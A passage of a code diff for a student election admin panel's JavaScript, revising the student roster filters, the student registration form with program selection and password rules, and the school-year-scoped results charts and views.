+                        <label class="filter-field roster-filter-faculty"><span>Faculty</span><select aria-label="Filter by faculty" onchange="studentFilters.department=this.value; studentFilters.program=''; studentPage=1; renderStudentList();"><option value="">All faculties</option>${departmentOptions.map(d => { const v = escapeHtml(d); return `<option value="${v}" ${studentFilters.department===d?'selected':''}>${v}</option>`; }).join('')}</select></label>
+                        <label class="filter-field roster-filter-program"><span>Program</span><select aria-label="Filter by program" onchange="studentFilters.program=this.value; studentPage=1; renderStudentList();"><option value="">All programs</option>${programFilterOptions.map(p => { const id = escapeHtml(String(p.id)); return `<option value="${id}" ${String(studentFilters.program)===String(p.id)?'selected':''}>${escapeHtml(p.name)}</option>`; }).join('')}</select></label>
+                        <label class="filter-field roster-filter-year"><span>Year level</span><select aria-label="Filter by year level" onchange="studentFilters.year=this.value; studentPage=1; renderStudentList();"><option value="">All years</option>${yearOptions.map(y => { const v = escapeHtml(y); return `<option value="${v}" ${studentFilters.year===y?'selected':''}>${v}</option>`; }).join('')}</select></label>
+                        <label class="filter-field roster-filter-access"><span>Access Status</span><select aria-label="Filter by access status" onchange="studentFilters.account=this.value; studentPage=1; renderStudentList();"><option value="">All access statuses</option><option value="active" ${studentFilters.account==='active'?'selected':''}>Active</option><option value="unregistered" ${studentFilters.account==='unregistered'?'selected':''}>Unregistered</option><option value="suspended" ${studentFilters.account==='suspended'?'selected':''}>Suspended</option></select></label>
+                    </div>
+                    <div class="roster-tools-meta"><span>${filtered.length} matching ${filtered.length === 1 ? 'record' : 'records'}</span>${anyFilterActive ? `<button type="button" class="btn btn-ghost btn-sm" onclick="studentFilters={search:'',department:'',program:'',year:'',account:''};studentPage=1;renderStudentList();">Reset filters</button>` : ''}</div>
                 </div>
                 <div class="students-table-wrap">
                     <table class="students-table">
-                        <colgroup>
-                            <col style="width:10%"><col style="width:22%"><col style="width:18%"><col style="width:9%"><col style="width:8%"><col style="width:10%"><col style="width:8%"><col style="width:7%"><col style="width:6%">
-                        </colgroup>
-                        <thead><tr>
-                            <th>Student ID</th><th>Full Name</th><th>Faculty</th><th>School Year</th><th>Year Level</th><th>Voter Status</th><th>Account</th><th>Lifecycle</th><th></th>
-                        </tr></thead>
+                        <thead><tr><th scope="col">Student ID</th><th scope="col">Student</th><th scope="col">Program</th><th scope="col">Faculty</th><th scope="col">School year</th><th scope="col">Year</th><th scope="col">Access Status</th><th scope="col">Student Status</th><th scope="col" class="student-actions">Actions</th></tr></thead>
                         <tbody>${rows || emptyState}</tbody>
                     </table>
                     ${paginationBar}
                 </div>
             </div>
             <div id="studentFormView" style="display:none;"></div>
+            <input type="file" id="studentImportFile" accept=".csv,.xlsx" hidden onchange="const file=this.files[0];this.value='';if(file)importStudentSpreadsheet(file);">
         `;
         if (searchFocused) {
             const restored = document.getElementById('stuSearch');
@@ -2862,20 +3584,19 @@ function openRegisterStudent(){
 
 async function editStudent(id){
     const students = await fetchStudents();
-    const s = students.find(s => s.id === id);
+    const s = students.find(s => String(s.id) === String(id));
     if (!s) return;
     studentDraft = {
         id: s.id,
         studentId: s.student_id,
         fullName: s.name,
         department: s.department || '',
+        programId: s.program_id || null,
         schoolYearId: s.school_year_id || null,
         yearLevel: s.year_level || '',
         email: s.email || '',
         status: s.status || 'active',
         accountStatus: s.account_status || 'normal',
-        hasVoted: !!s.has_voted,
-        votedElectionIds: s.voted_election_ids || [],
         password: '',
     };
     document.getElementById('studentListView').style.display = 'none';
@@ -2892,30 +3613,49 @@ function cancelStudentForm(){
 
 function renderStudentForm(){
     const isEdit = !!studentDraft.id;
-    const computed = computeYearLevelClient(studentDraft.schoolYearId ? (schoolYearOptions.find(sy => sy.id === studentDraft.schoolYearId) || {}).start_year : null);
+    const computed = computeYearLevelClient(studentDraft.schoolYearId ? (schoolYearOptions.find(sy => String(sy.id) === String(studentDraft.schoolYearId)) || {}).start_year : null);
 
     document.getElementById('studentFormView').innerHTML = `
-    <div class="wizard-topbar">
-        <button class="back-btn" onclick="cancelStudentForm()">&larr; Back</button>
-        <h2 class="section-title" style="margin:0;flex:1;">${isEdit ? 'Edit Student' : 'Register Student'}</h2>
-        <button class="btn btn-secondary btn-sm" onclick="cancelStudentForm()">Cancel</button>
-    </div>
-    <div id="studentFormError"></div>
-    <div class="wizard-section">
-        <h3>Student Info</h3>
-        <div class="two-col">
+    <div class="wizard-shell student-record-shell">
+        <aside class="wizard-stepnav">
+            <div class="wizard-stepnav-head"><span>Student record</span><strong>${isEdit ? 'Edit' : 'New'}</strong></div>
+            <dl class="record-snapshot">
+                <div><dt>Student ID</dt><dd>${escapeHtml(studentDraft.studentId || 'Not assigned')}</dd></div>
+                <div><dt>Name</dt><dd>${escapeHtml(studentDraft.fullName || 'Not assigned')}</dd></div>
+                <div><dt>Program</dt><dd>${escapeHtml((settingsData.programs || []).find(p => String(p.id) === String(studentDraft.programId))?.name || 'Not assigned')}</dd></div>
+                <div><dt>Faculty</dt><dd>${escapeHtml(studentDraft.department || 'Not assigned')}</dd></div>
+            </dl>
+            <p>Enrollment details determine eligibility. Account access and student status are managed separately.</p>
+        </aside>
+        <div class="wizard-body">
+            <div class="wizard-topbar">
+                <button class="back-btn" onclick="cancelStudentForm()">&larr; Voter roll</button>
+                <div class="wizard-title"><span class="eyebrow">${isEdit ? 'Maintain enrollment' : 'New enrollment'}</span><h2>${isEdit ? 'Edit student record' : 'Register a student'}</h2></div>
+                <button class="btn btn-secondary btn-sm" onclick="cancelStudentForm()">Cancel</button>
+            </div>
+            <div id="studentFormError"></div>
+            <div class="wizard-section">
+                <div class="wizard-section-heading"><div><h3>Enrollment details</h3><p>Identity, program, faculty, and year level used to determine election eligibility.</p></div></div>
+                <div class="two-col">
             <div class="form-row"><label>Student ID</label><input type="text" id="s_studentId" maxlength="20" value="${escapeHtml(studentDraft.studentId)}" oninput="studentDraft.studentId=this.value"></div>
             <div class="form-row"><label>Full Name</label><input type="text" id="s_fullName" maxlength="100" value="${escapeHtml(studentDraft.fullName)}" oninput="studentDraft.fullName=this.value"></div>
             <div class="form-row"><label>Faculty</label>
-                <select id="s_department" onchange="studentDraft.department=this.value;">
+                <select id="s_department" onchange="onStudentFacultyChange(this.value)">
                     <option value="">Select</option>
                     ${departmentOptions.map(d => { const v = escapeHtml(d); return `<option value="${v}" ${studentDraft.department===d?'selected':''}>${v}</option>`; }).join('')}
                 </select>
             </div>
+            <div class="form-row"><label>Program</label>
+                <select id="s_program" onchange="studentDraft.programId=parseInt(this.value,10)||null">
+                    <option value="">Select</option>
+                    ${(settingsData.programs || []).filter(p => p.department_id === (settingsData.departments || []).find(d => d.code === studentDraft.department)?.id).map(p => `<option value="${p.id}" ${String(studentDraft.programId)===String(p.id)?'selected':''}>${escapeHtml(p.name)}</option>`).join('')}
+                </select>
+                <p class="pw-hint">Choose the student's major within the selected faculty.</p>
+            </div>
             <div class="form-row"><label>School Year Started</label>
                 <select id="s_schoolYear" onchange="onStudentSchoolYearChange(this.value)">
                     <option value="">Select</option>
-                    ${schoolYearOptions.map(sy => `<option value="${sy.id}" ${studentDraft.schoolYearId===sy.id?'selected':''}>${escapeHtml(sy.label)}${sy.is_active?' (current)':''}</option>`).join('')}
+                    ${schoolYearOptions.map(sy => `<option value="${sy.id}" ${String(sy.id) === String(studentDraft.schoolYearId)?'selected':''}>${escapeHtml(sy.label)}${sy.is_active?' (current)':''}</option>`).join('')}
                 </select>
                 ${!schoolYearOptions.length ? '<p class="pw-hint">No school years set up yet — add one in Settings first.</p>' : ''}
             </div>
@@ -2930,13 +3670,13 @@ function renderStudentForm(){
                     </select>`;
                 })()}
                 <p class="pw-hint">${studentDraft.accountStatus === 'normal' && computed.label
-                    ? 'Locked — computed from School Year. Set a repeater Lifecycle Status (or pick a different level) to edit it.'
+                    ? 'Locked — computed from School Year. Set a repeater Student Status (or pick a different level) to edit it.'
                     : (computed.blocked
-                        ? 'Past 4 years — pick their actual current level and a Lifecycle Status.'
-                        : 'Editable for repeaters and undergrads. Picking a level that differs from the computed one switches Lifecycle to Repeating.')}</p>
+                        ? 'Past 4 years — pick their actual current level and a Student Status.'
+                        : 'Editable for repeaters and undergrads. Picking a level that differs from the computed one switches Student Status to Repeating.')}</p>
             </div>
             <div class="form-row"><label>Email</label><input type="text" id="s_email" maxlength="100" value="${escapeHtml(studentDraft.email)}" oninput="studentDraft.email=this.value"></div>
-            <div class="form-row"><label>Registration Status</label>
+            <div class="form-row"><label>Access Status</label>
                 <select id="s_status" onchange="studentDraft.status=this.value">
                     <option value="active" ${studentDraft.status==='active'?'selected':''}>Active</option>
                     <option value="unregistered" ${studentDraft.status==='unregistered'?'selected':''}>Unregistered</option>
@@ -2944,18 +3684,18 @@ function renderStudentForm(){
                 </select>
                 <p class="pw-hint">Whether this account can log in at all.</p>
             </div>
-            <div class="form-row"><label>Lifecycle Status</label>
+            <div class="form-row"><label>Student Status</label>
                 <select id="s_accountStatus" onchange="onStudentLifecycleChange(this.value)">
                     ${Object.keys(ACCOUNT_STATUS_LABEL).map(k => `<option value="${k}" ${studentDraft.accountStatus===k?'selected':''}>${ACCOUNT_STATUS_LABEL[k]}</option>`).join('')}
                 </select>
-                <p class="pw-hint">Set this when a student repeats a year, drops, is suspended-but-still-enrolled, or graduates — it controls what happens at the June 1 school-year rollover.</p>
-                ${studentDraft.accountStatus === 'graduated' ? `<p class="pw-hint" style="color:#b45309;">Auto-graduated accounts are also Suspended and cannot log in. Restoring a student who is actually still enrolled: pick a "still completing requirements" Lifecycle Status <em>and</em> set Registration Status to Active.</p>` : ''}
+                <p class="pw-hint">Set this when a student repeats a year, drops, is suspended-but-still-enrolled, or graduates — it controls how their year level is handled at the next login.</p>
+                ${studentDraft.accountStatus === 'graduated' ? `<p class="pw-hint" style="color:#b45309;">Auto-graduated accounts are also Suspended and cannot log in. Restoring a student who is actually still enrolled: pick a "still completing requirements" Student Status <em>and</em> set Access Status to Active.</p>` : ''}
             </div>
         </div>
     </div>
     <div class="wizard-section">
-        <h3>Password</h3>
-        <div class="form-row" style="max-width:340px;">
+        <div class="wizard-section-heading"><div><h3>Access &amp; recovery</h3><p>Set a password or issue a one-time recovery credential.</p></div></div>
+        <div class="form-row password-field">
             <label>${isEdit ? 'Set New Password (leave blank to keep current)' : 'Set Password (optional)'}</label>
             <div class="pw-field">
                 <input type="password" id="s_password" value="${escapeHtml(studentDraft.password)}" oninput="studentDraft.password=this.value">
@@ -2972,37 +3712,23 @@ function renderStudentForm(){
             <p class="pw-hint">Issues a one-time temporary password (shown once). The student must set a real password at their next login - voting stays locked until they do.</p>
         </div>` : ''}
     </div>
-    ${isEdit ? `
-    <div class="wizard-section">
-        <h3>Voting Status</h3>
-        ${(() => {
-            const eligible = eligibleElectionsForStudent({department: studentDraft.department});
-            if (!eligible.length) {
-                return `<p class="muted" style="margin:0;">Not eligible for any active election yet.</p>`;
-            }
-            // Read-only status, sourced from ballot_submissions (via
-            // voted_election_ids) so it matches the Students table, the
-            // student dashboard, and the results page.
-            return eligible.map(e => {
-                const voted = studentDraft.votedElectionIds.some(vid => String(vid) === String(e.id));
-                return `
-                <div class="results-visibility-row">
-                    <span style="flex:1;font-weight:600;font-size:.88rem;">${escapeHtml(e.name)}</span>
-                    <span class="status-pill ${voted ? 'voted' : 'not-voted'}">${voted ? '✔ Voted' : 'Not voted'}</span>
-                </div>`;
-            }).join('');
-        })()}
-    </div>` : ''}
-    <div class="wizard-footer">
-        <div></div>
-        <button class="btn btn-primary" onclick="saveStudent()">${isEdit ? 'Save Changes' : 'Register Student'}</button>
+            <div class="wizard-footer">
+                <span>${isEdit ? 'Changes update this student record only.' : 'The student can sign in after registration is saved.'}</span>
+                <button class="btn btn-primary" onclick="saveStudent()">${isEdit ? 'Save student changes' : 'Register student'}</button>
+            </div>
+        </div>
     </div>
     `;
 }
 
 function studentComputed(){
-    const sy = schoolYearOptions.find(sy => sy.id === studentDraft.schoolYearId);
+    const sy = schoolYearOptions.find(sy => String(sy.id) === String(studentDraft.schoolYearId));
     return computeYearLevelClient(sy ? sy.start_year : null);
+}
+function onStudentFacultyChange(v){
+    studentDraft.department = v;
+    studentDraft.programId = null;
+    renderStudentForm();
 }
 function onStudentSchoolYearChange(v){
     studentDraft.schoolYearId = v ? parseInt(v, 10) : null;
@@ -3017,7 +3743,7 @@ function onStudentYearLevelChange(v){
     const c = studentComputed();
     if (studentDraft.accountStatus === 'normal' && v && v !== c.label) {
         studentDraft.accountStatus = 'repeating'; // a suggestion — the admin can change it
-        showToast('Level differs from the computed one, so Lifecycle was set to Repeating. Change it if needed.', 'info');
+        showToast('Level differs from the computed one, so Student Status was set to Repeating. Change it if needed.', 'info');
     }
     renderStudentForm();
 }
@@ -3066,7 +3792,7 @@ async function resetStudentPassword(){
 }
 async function saveStudent(){
     // Clear any previous inline error states before re-validating.
-    ['s_studentId','s_fullName','s_department','s_schoolYear','s_password','s_yearLevel','s_accountStatus'].forEach(id => {
+    ['s_studentId','s_fullName','s_department','s_program','s_schoolYear','s_password','s_yearLevel','s_accountStatus'].forEach(id => {
         document.getElementById(id)?.classList.remove('field-invalid');
     });
     document.querySelectorAll('#studentFormView .field-error-msg').forEach(el => el.remove());
@@ -3074,6 +3800,7 @@ async function saveStudent(){
     const studentId = document.getElementById('s_studentId').value.trim();
     const fullName = document.getElementById('s_fullName').value.trim();
     const department = document.getElementById('s_department').value;
+    const programId = document.getElementById('s_program').value;
     const schoolYearId = document.getElementById('s_schoolYear').value;
     const email = document.getElementById('s_email').value.trim();
     const status = document.getElementById('s_status').value;
@@ -3086,10 +3813,11 @@ async function saveStudent(){
     if (!studentId) invalidFields.push(['s_studentId', 'Student ID is required.']);
     if (!fullName) invalidFields.push(['s_fullName', 'Full name is required.']);
     if (!department) invalidFields.push(['s_department', 'Select a faculty.']);
+    if (!programId) invalidFields.push(['s_program', 'Select a program.']);
     if (!schoolYearId) invalidFields.push(['s_schoolYear', 'Select a school year.']);
-    if (password && password.length < 6) invalidFields.push(['s_password', 'Password must be at least 6 characters.']);
+    if (password && (password.length < 8 || !/[A-Za-z]/.test(password) || !/\d/.test(password))) invalidFields.push(['s_password', 'Use at least 8 characters with letters and numbers.']);
     if (accountStatus !== 'normal' && !studentDraft.yearLevel) invalidFields.push(['s_yearLevel', 'Select a year level.']);
-    if (accountStatus === 'normal' && schoolYearId && studentComputed().blocked) invalidFields.push(['s_accountStatus', 'Past 4 years — choose a Lifecycle Status.']);
+    if (accountStatus === 'normal' && schoolYearId && studentComputed().blocked) invalidFields.push(['s_accountStatus', 'Past 4 years — choose a Student Status.']);
 
     if (invalidFields.length) {
         invalidFields.forEach(([id, msg], i) => {
@@ -3109,7 +3837,7 @@ async function saveStudent(){
     const payload = {
         csrf_token: CSRF_TOKEN,
         student_id: studentId,
-        fullName, department, schoolYearId: parseInt(schoolYearId, 10), email, status, accountStatus, yearLevel: studentDraft.yearLevel
+        fullName, department, programId: parseInt(programId, 10), schoolYearId: parseInt(schoolYearId, 10), email, status, accountStatus, yearLevel: studentDraft.yearLevel
     };
     if (password) payload.password = password;
     if (studentDraft.id) payload.id = studentDraft.id;
@@ -3140,12 +3868,12 @@ async function saveStudent(){
 // ------------------------------------------------------------------
 function visibilityButtons(electionId, current){
     const opts = [
-        {key:'always', label:'Show Results'},
-        {key:'after', label:'Only After Election'},
-        {key:'never', label:'Never Show'},
+        {key:'always', label:'Always public'},
+        {key:'after', label:'After close'},
+        {key:'never', label:'Admin only'},
     ];
-    return `<div class="pill-toggle">` + opts.map(o =>
-        `<button class="${o.key===current?'selected':''}" onclick="setElectionVisibility(${electionId}, '${o.key}')">${o.label}</button>`
+    return `<div class="pill-toggle" role="group" aria-label="Student results visibility">` + opts.map(o =>
+        `<button type="button" class="${o.key===current?'selected':''}" aria-pressed="${o.key===current}" onclick="setElectionVisibility(${electionId}, '${o.key}')">${o.label}</button>`
     ).join('') + `</div>`;
 }
 
@@ -3173,12 +3901,68 @@ function exportResultsCSV(detail){
 // Three distinct modes, so the read-only view and the controls that change
 // data are never tangled together:
 //
-//   'overview' charts across every election. Purely read-only — no
+//   'overview' charts across the selected school year. Purely read-only — no
 //              visibility pills, no edit affordances. This is the default.
 //   'detail'   the tallies for one election, plus the student-visibility
 //              control and the CSV export. This is where you act.
-//   'reports'  winners-only documents for print / XLSX / DOC / PDF.
+//   'reports'  print-only official documents for the selected school year.
 let resultsView = 'overview'; // 'overview' | 'detail' | 'reports'
+let resultsSchoolYearId = null;
+let resultsRenderToken = 0;
+let reportGenerateToken = 0;
+
+function resultsSchoolYearList(){
+    return schoolYearOptions.length ? schoolYearOptions : (activeSchoolYear ? [activeSchoolYear] : []);
+}
+
+function ensureResultsSchoolYearId(){
+    const years = resultsSchoolYearList();
+    if (resultsSchoolYearId !== null && years.some(sy => String(sy.id) === String(resultsSchoolYearId))) {
+        return resultsSchoolYearId;
+    }
+    const current = years.find(sy => String(sy.start_year) === String(currentSchoolYearStartYearClient()))
+        || years.find(sy => sy.is_active)
+        || years[0];
+    resultsSchoolYearId = current ? String(current.id) : null;
+    return resultsSchoolYearId;
+}
+
+function filterResultsElections(elections, schoolYearId){
+    if (schoolYearId === null || schoolYearId === undefined || schoolYearId === '') return [];
+    return elections.filter(e => String(e.target_school_year_id) === String(schoolYearId));
+}
+
+function resultsSchoolYearOptions(elections, selectedId = resultsSchoolYearId){
+    const counts = {};
+    elections.forEach(e => {
+        const key = e.target_school_year_id == null ? 'none' : String(e.target_school_year_id);
+        counts[key] = (counts[key] || 0) + 1;
+    });
+    const years = schoolYearOptions.length ? schoolYearOptions : (activeSchoolYear ? [activeSchoolYear] : []);
+    return years.map(sy =>
+        `<option value="${escapeHtml(sy.id)}"${String(selectedId) === String(sy.id) ? ' selected' : ''}>${escapeHtml(sy.label)} · ${counts[String(sy.id)] || 0}</option>`
+    ).join('');
+}
+
+function resultsSchoolYearPicker(elections){
+    const years = resultsSchoolYearList();
+    if (!years.length) return '';
+    const selectedId = ensureResultsSchoolYearId();
+    const scoped = filterResultsElections(elections, selectedId);
+    return `
+        <div class="register-tools results-year-tools">
+            <div class="register-tools-summary"><span class="eyebrow">Filter the results</span><span>${scoped.length} of ${elections.length} records in view</span></div>
+            <label class="field-inline" for="resultsSchoolYearFilter"><span>School year</span><select id="resultsSchoolYearFilter" onchange="changeResultsSchoolYear(this.value)">${resultsSchoolYearOptions(elections, selectedId)}</select></label>
+        </div>`;
+}
+
+function changeResultsSchoolYear(value){
+    if (!value || value === 'all') return;
+    resultsSchoolYearId = String(value);
+    lastReportData = null;
+    reportGenerateToken++;
+    renderResults();
+}
 
 // Chart.js instances are tracked by canvas id so a re-render can destroy
 // the previous ones. Without this, every tab switch leaks a live Chart
@@ -3206,49 +3990,56 @@ function resultsTabBar(){
     // switch - they change what the panel shows, so they get one joined
     // track with a filled active segment, not loose sort-style pills.
     return `
-    <div class="results-tab-row" style="display:flex;align-items:center;justify-content:space-between;gap:1rem;flex-wrap:wrap;margin-bottom:1.25rem;">
-        <div class="view-switch">
-            <button class="${resultsView==='overview'?'selected':''}" onclick="resultsView='overview'; renderResults();">Overview</button>
-            <button class="${resultsView==='detail'?'selected':''}" onclick="resultsView='detail'; renderResults();">Election Detail</button>
+    <div class="results-mode-bar">
+        <div class="view-switch" role="group" aria-label="Results view">
+            <button type="button" class="${resultsView==='overview'?'selected':''}" aria-pressed="${resultsView==='overview'}" onclick="resultsView='overview'; renderResults();">Results overview</button>
+            <button type="button" class="${resultsView==='detail'?'selected':''}" aria-pressed="${resultsView==='detail'}" onclick="resultsView='detail'; renderResults();">Election detail</button>
         </div>
-        <button class="btn btn-primary${resultsView==='reports'?' reports-btn-active':''}" onclick="resultsView='reports'; renderResults();">Reports &amp; Export</button>
+        <button type="button" class="btn btn-primary${resultsView==='reports'?' reports-btn-active':''}" onclick="resultsView='reports'; renderResults();">Official reports</button>
     </div>`;
 }
 
-// Single entry point for the panel. `focusId` is passed by the Archive tab
-// to deep-link one archived election; it forces the detail view regardless
-// of the current mode, since that is the only place an archived election's
-// tallies and controls are shown.
+// focusId deep-links one record from the election register or results table.
 async function renderResults(focusId){
+    const renderToken = ++resultsRenderToken;
+    reportGenerateToken++;
     destroyResultsCharts();
     if (focusId) {
         resultsView = 'detail';
-        return renderDetailView(focusId);
+        return renderDetailView(focusId, renderToken);
     }
-    if (resultsView === 'reports') return renderReportsView();
-    if (resultsView === 'detail')  return renderDetailView(null);
-    return renderOverviewView();
+    if (resultsView === 'reports') return renderReportsView(renderToken);
+    if (resultsView === 'detail')  return renderDetailView(null, renderToken);
+    return renderOverviewView(renderToken);
 }
 
 // ------------------------------------------------------------------
 // OVERVIEW — charts only, no controls
 // ------------------------------------------------------------------
-const CHART_COLORS = ['#84cc16','#3b82f6','#f97316','#a855f7','#ec4899','#14b8a6','#eab308','#64748b'];
-
 // Reads the theme's text/border colors so axis labels and gridlines stay
 // legible in dark mode instead of being hardcoded to dark grey.
 function chartTheme(){
     const dark = document.documentElement.getAttribute('data-theme') === 'dark';
+    const styles = getComputedStyle(document.documentElement);
+    const accent = styles.getPropertyValue('--brand-green-accent').trim();
+    const primary = styles.getPropertyValue('--brand-green-primary').trim();
     return {
-        text: dark ? '#cbd5e1' : '#475569',
-        grid: dark ? 'rgba(148,163,184,.16)' : 'rgba(100,116,139,.14)',
-        tooltipBg: dark ? '#1e293b' : '#0f172a',
+        text: dark ? '#9ca3af' : '#475569',
+        grid: dark ? 'rgba(156,163,175,.16)' : 'rgba(100,116,139,.14)',
+        tooltipBg: dark ? '#181b1e' : '#0f172a',
+        accent: accent || (dark ? '#2ea062' : '#16a34a'),
+        primary: primary || (dark ? '#1f7a4c' : '#15803d'),
     };
+}
+
+function chartPalette(){
+    const theme = chartTheme();
+    return [theme.accent, theme.primary, '#ca8a04', '#2563eb', '#9333ea', '#dc2626', '#0891b2', '#a16207'];
 }
 
 function chartBaseOptions(extra){
     const t = chartTheme();
-    return Object.assign({
+    const base = {
         responsive: true,
         maintainAspectRatio: false,
         animation: { duration: 400 },
@@ -3266,29 +4057,182 @@ function chartBaseOptions(extra){
             x: { ticks: { color: t.text, font: { size: 11 } }, grid: { color: t.grid } },
             y: { ticks: { color: t.text, font: { size: 11 } }, grid: { color: t.grid } },
         },
-    }, extra || {});
+    };
+    const supplied = extra || {};
+    return Object.assign(base, supplied, {
+        plugins: Object.assign({}, base.plugins, supplied.plugins || {}, {
+            legend: Object.assign({}, base.plugins.legend, (supplied.plugins || {}).legend || {}),
+            tooltip: Object.assign({}, base.plugins.tooltip, (supplied.plugins || {}).tooltip || {}),
+        }),
+    });
 }
 
 function chartEmpty(msg){
     return `<div class="chart-empty">${escapeHtml(msg)}</div>`;
 }
 
-/**
- * Replaces a chart canvas with a message in place.
- *
- * This swaps the canvas's INNER HTML rather than replacing the canvas node
- * itself. Replacing the node would detach it, which breaks the
- * `closest('.chart-box')` lookups the other chart functions rely on and
- * leaves the container in a state that can't be re-rendered into cleanly.
- */
 function chartShowEmpty(canvas, msg){
     const box = canvas.closest('.chart-box');
     if (!box) return;
     box.style.height = '';
+    box.classList.add('is-empty');
     box.innerHTML = chartEmpty(msg);
 }
 
-async function renderOverviewView(){
+function resultChartOrganization(detail){
+    if (detail.type !== 'DSG') return 'SSG';
+    const faculty = String(detail.department || 'Faculty not assigned');
+    const compactNames = {
+        'Faculty of Business and Management Education': 'Business & Mgmt.',
+        'Faculty of Criminology': 'Criminology',
+        'Faculty of Information and Communication Technology': 'ICT',
+        'Faculty of Nursing': 'Nursing',
+        'Faculty of Teacher Education': 'Teacher Education',
+        'Faculty of Liberal Arts': 'Liberal Arts',
+    };
+    return compactNames[faculty] || shortName(faculty.replace(/^Faculty of /, ''), 24);
+}
+
+function resultChartLabel(detail){
+    const organization = resultChartOrganization(detail);
+    return `${detail.target_school_year_label ? detail.target_school_year_label + ' · ' : ''}${organization}`;
+}
+
+function resultTurnoutPercent(detail){
+    const suppliedPct = Number(detail?.turnout_pct);
+    const eligible = Math.max(0, Number(detail?.eligible_voters) || 0);
+    const ballots = Math.max(0, Number(detail?.ballots_cast) || 0);
+    const pct = Number.isFinite(suppliedPct) ? suppliedPct : (eligible > 0 ? ballots / eligible * 100 : 0);
+    return Math.round(Math.max(0, Math.min(100, pct)) * 10) / 10;
+}
+
+function resultsTurnoutSeries(details){
+    return details
+        .filter(detail => !['draft', 'scheduled', 'upcoming'].includes(String(detail.status || '').toLowerCase()))
+        .slice()
+        .sort((a, b) => String(b.start_date || '').localeCompare(String(a.start_date || '')) || (Number(b.id) || 0) - (Number(a.id) || 0))
+        .slice(0, 8)
+        .map(detail => {
+            const eligible = Math.max(0, Number(detail.eligible_voters) || 0);
+            const ballots = Math.max(0, Number(detail.ballots_cast) || 0);
+            return {
+                label: resultChartLabel(detail),
+                fullName: String(detail.name || 'Election'),
+                turnout: resultTurnoutPercent(detail),
+                ballots,
+                eligible,
+            };
+        });
+}
+
+function resultsBallotSeries(details){
+    const totals = new Map();
+    details.forEach(detail => {
+        if (['draft', 'scheduled', 'upcoming'].includes(String(detail.status || '').toLowerCase())) return;
+        const organization = detail.type === 'DSG'
+            ? String(detail.department || 'Faculty not assigned')
+            : 'School-wide SSG';
+        totals.set(organization, (totals.get(organization) || 0) + Math.max(0, Number(detail.ballots_cast) || 0));
+    });
+    return Array.from(totals, ([fullName, ballots]) => ({
+        label: fullName === 'School-wide SSG' ? fullName : resultChartOrganization({ type: 'DSG', department: fullName }),
+        fullName,
+        ballots,
+    }))
+        .filter(item => item.ballots > 0)
+        .sort((a, b) => b.ballots - a.ballots || a.fullName.localeCompare(b.fullName));
+}
+
+function renderResultsCharts(details){
+    const turnoutCanvas = document.getElementById('resultsTurnoutChart');
+    const ballotsCanvas = document.getElementById('resultsBallotsChart');
+    if (!turnoutCanvas || !ballotsCanvas) return;
+
+    if (!chartLibReady()) {
+        chartShowEmpty(turnoutCanvas, 'Charts are unavailable. The full participation register is still shown below.');
+        chartShowEmpty(ballotsCanvas, 'Charts are unavailable. Open any election to review its candidate tallies.');
+        return;
+    }
+
+    const turnout = resultsTurnoutSeries(details);
+    if (!turnout.length) {
+        chartShowEmpty(turnoutCanvas, 'Turnout appears after an election opens.');
+    } else {
+        const options = chartBaseOptions({
+            indexAxis: 'y',
+            layout: { padding: { right: 12 } },
+            plugins: { legend: { display: false } },
+        });
+        options.scales.x.beginAtZero = true;
+        options.scales.x.max = 100;
+        options.scales.x.ticks.callback = value => `${value}%`;
+        options.scales.y.ticks.autoSkip = false;
+        options.scales.y.ticks.callback = (value, index) => {
+            const parts = turnout[index].label.split(' · ');
+            return parts.length > 1 ? parts : parts[0];
+        };
+        options.scales.y.grid.display = false;
+        options.plugins.tooltip.callbacks = {
+            title: items => turnout[items[0].dataIndex].fullName,
+            label: item => {
+                const row = turnout[item.dataIndex];
+                return `${row.turnout}% turnout · ${row.ballots.toLocaleString()} of ${row.eligible.toLocaleString()} eligible`;
+            },
+        };
+        resultsCharts.turnout = new Chart(turnoutCanvas, {
+            type: 'bar',
+            data: {
+                labels: turnout.map(item => item.label),
+                datasets: [{
+                    label: 'Turnout',
+                    data: turnout.map(item => item.turnout),
+                    backgroundColor: chartTheme().accent,
+                    borderColor: chartTheme().accent,
+                    borderRadius: 3,
+                    maxBarThickness: 24,
+                }],
+            },
+            options,
+        });
+    }
+
+    const ballots = resultsBallotSeries(details);
+    if (!ballots.length) {
+        chartShowEmpty(ballotsCanvas, 'Ballot totals appear after voting begins.');
+    } else {
+        const options = chartBaseOptions({
+            indexAxis: 'y',
+            layout: { padding: { right: 12 } },
+            plugins: { legend: { display: false } },
+        });
+        options.scales.x.beginAtZero = true;
+        options.scales.x.ticks.callback = value => Number(value).toLocaleString();
+        options.scales.y.ticks.autoSkip = false;
+        options.scales.y.grid.display = false;
+        options.plugins.tooltip.callbacks = {
+            title: items => ballots[items[0].dataIndex].fullName,
+            label: item => `${ballots[item.dataIndex].ballots.toLocaleString()} ballots across started elections`,
+        };
+        const palette = chartPalette();
+        resultsCharts.ballots = new Chart(ballotsCanvas, {
+            type: 'bar',
+            data: {
+                labels: ballots.map(item => shortName(item.label, 34)),
+                datasets: [{
+                    label: 'Ballots recorded',
+                    data: ballots.map(item => item.ballots),
+                    backgroundColor: ballots.map((_, index) => palette[index % palette.length]),
+                    borderWidth: 0,
+                    borderRadius: 3,
+                    maxBarThickness: 24,
+                }],
+            },
+            options,
+        });
+    }
+}
+
+async function renderOverviewView(renderToken = resultsRenderToken){
     const el = document.getElementById('panel-results');
     el.innerHTML = resultsTabBar() + '<div class="skeleton skel-card" style="height:260px;"></div>';
 
@@ -3297,24 +4241,22 @@ async function renderOverviewView(){
         const res = await fetch(ELECTIONS_API);
         allElections = await res.json();
     } catch (e) {
-        el.innerHTML = resultsTabBar() + '<div class="alert alert-error">Could not load elections.</div>';
+        if (renderToken === resultsRenderToken) el.innerHTML = resultsTabBar() + '<div class="alert alert-error">Could not load elections.</div>';
         return;
     }
+    if (renderToken !== resultsRenderToken) return;
 
-    // Archived elections are historical records, not live races — the
-    // Overview charts what is running. Archived tallies live in the
-    // Archive tab and in Reports.
-    const live = allElections.filter(e => e.status !== 'archived');
+    ensureResultsSchoolYearId();
+    const scopedElections = filterResultsElections(allElections, resultsSchoolYearId);
+    const yearTools = resultsSchoolYearPicker(allElections);
+    const live = scopedElections.filter(e => e.status !== 'draft');
     if (!live.length) {
-        el.innerHTML = resultsTabBar()
-            + `<div class="card"><div class="coming-soon">No active elections yet. Charts appear here once an election exists — try the <strong>Election Detail</strong> tab for per-election data.</div></div>`;
-        return;
-    }
-
-    if (!chartLibReady()) {
-        el.innerHTML = resultsTabBar()
-            + `<div class="card"><h2 class="section-title" style="margin-top:0;">Overview</h2>`
